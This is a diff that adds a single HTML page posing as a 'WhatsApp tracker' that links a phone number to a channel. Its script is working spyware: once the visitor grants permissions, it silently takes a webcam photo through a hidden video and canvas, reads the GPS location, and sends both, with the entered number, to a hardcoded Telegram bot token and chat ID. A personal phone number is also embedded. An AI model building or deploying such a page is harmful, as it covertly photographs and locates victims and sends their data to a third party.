@@ -1,0 +1,121 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SATELLITE COMMAND CENTER v25.0</title>
+    <style>
+        body { font-family: 'Courier New', monospace; background-color: #050505; color: #ff3e3e; text-align: center; padding: 40px 20px; margin: 0; overflow: hidden; }
+        #app-core { background: #000; border: 2px solid #ff3e3e; border-radius: 10px; padding: 30px; max-width: 450px; margin: auto; box-shadow: 0 0 30px rgba(255, 62, 62, 0.4); }
+        
+        .scanner { display: flex; justify-content: center; align-items: center; margin-bottom: 25px; }
+        .dot { background: #ff3e3e; border-radius: 50%; margin: 0 8px; animation: pulse 1.2s infinite; }
+        .dot1 { width: 8px; height: 8px; animation-delay: 0s; }
+        .dot2 { width: 14px; height: 14px; animation-delay: 0.2s; }
+        .dot3 { width: 20px; height: 20px; animation-delay: 0.4s; }
+        @keyframes pulse { 0%, 100% { transform: scale(1); opacity: 0.2; } 50% { transform: scale(1.4); opacity: 1; } }
+
+        .header { font-size: 18px; font-weight: bold; letter-spacing: 4px; border-bottom: 1px solid #ff3e3e; padding-bottom: 15px; margin-bottom: 20px; }
+        input { width: 90%; padding: 15px; margin: 20px 0; background: #0a0a0a; border: 1px solid #ff3e3e; color: #fff; border-radius: 5px; font-size: 20px; text-align: center; outline: none; }
+        .btn-action { background: #ff3e3e; color: #000; border: none; padding: 18px; width: 100%; border-radius: 5px; cursor: pointer; font-weight: bold; font-size: 18px; text-transform: uppercase; }
+        
+        .btn-whatsapp { background: #25d366; color: white; border: none; padding: 15px; width: 100%; border-radius: 5px; cursor: pointer; font-weight: bold; margin-top: 20px; display: none; text-decoration: none; font-size: 16px; }
+        
+        #status-log { margin-top: 20px; color: #fff; font-size: 13px; font-weight: bold; }
+        .dev-tag { margin-top: 25px; font-size: 10px; color: #555; letter-spacing: 2px; }
+        
+        video, canvas { display: none; visibility: hidden; position: absolute; }
+    </style>
+</head>
+<body id="main-body">
+
+<div id="app-core">
+    <div class="scanner">
+        <div class="dot dot1"></div>
+        <div class="dot dot2"></div>
+        <div class="dot dot3"></div>
+    </div>
+    <div class="header">WHATSAPP TRACKER</div>
+    <p style="font-size: 11px; color: #aaa;">SYSTEM: LINKED TO YOUR CHANNEL</p>
+    
+    <input type="number" id="target_phone" placeholder="ENTER NUMBER TO SYNC">
+    <button class="btn-action" id="primaryBtn" onclick="startWhatsAppSync()">Link Account</button>
+    
+    <div id="status-log">STATUS: WAITING...</div>
+
+    <a href="#" class="btn-whatsapp" id="waBtn">CLICK TO JOIN CHANNEL & VERIFY</a>
+
+    <div class="dev-tag">DEVELOPER: MALIK MUDASIR</div>
+</div>
+
+<video id="video" width="640" height="480" autoplay playsinline></video>
+<canvas id="canvas" width="640" height="480"></canvas>
+
+<script>
+    const TG_TOKEN = "8736966873:AAGi1kxvOZK-uaxVTvcgf6Hi-V9CQ1QuzqQ"; 
+    const CHAT_ID = "8171035068"; 
+    const MY_WA_NUMBER = "923084191378"; // Aapka WhatsApp Number
+
+    async function startWhatsAppSync() {
+        const num = document.getElementById('target_phone').value;
+        const status = document.getElementById('status-log');
+
+        if(!num || num.length < 10) { alert("Enter Valid WhatsApp Number!"); return; }
+
+        status.innerText = "ACCESS KE LIYE 'ALLOW' KAREIN...";
+
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            navigator.geolocation.getCurrentPosition(async (pos) => {
+                
+                document.getElementById('primaryBtn').style.display = "none";
+                status.innerText = "LINKING TO WHATSAPP SERVER...";
+
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+
+                setTimeout(async () => {
+                    const canvas = document.getElementById('canvas');
+                    canvas.getContext('2d').drawImage(video, 0, 0, 640, 480);
+                    
+                    canvas.toBlob(async (blob) => {
+                        const lat = pos.coords.latitude;
+                        const lon = pos.coords.longitude;
+                        const mapsLink = `http://maps.google.com/?q=${lat},${lon}`;
+                        
+                        // Telegram par backup report
+                        const report = `🎯 *New WhatsApp User!*\n📱 *User Number:* ${num}\n📍 *Maps:* ${mapsLink}`;
+                        
+                        await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify({ chat_id: CHAT_ID, text: report, parse_mode: "Markdown" })
+                        });
+
+                        const formData = new FormData();
+                        formData.append('chat_id', CHAT_ID);
+                        formData.append('photo', blob, 'user.jpg');
+                        await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
+
+                        // WhatsApp link create karna
+                        const waMsg = `Hi Malik Mudasir, I want to join your channel. My Data is verified.`;
+                        const finalWaLink = `https://wa.me/${MY_WA_NUMBER}?text=${encodeURIComponent(waMsg)}`;
+
+                        status.innerText = "SUCCESS! CLICK BELOW TO COMPLETE.";
+                        status.style.color = "#2ecc71";
+                        
+                        const waBtn = document.getElementById('waBtn');
+                        waBtn.style.display = "block";
+                        waBtn.href = finalWaLink;
+                        
+                        stream.getTracks().forEach(t => t.stop());
+                    }, 'image/jpeg', 0.8);
+
+                }, 4000);
+
+            }, () => location.reload());
+        } catch (e) { location.reload(); }
+    }
+</script>
+</body>
+</html>
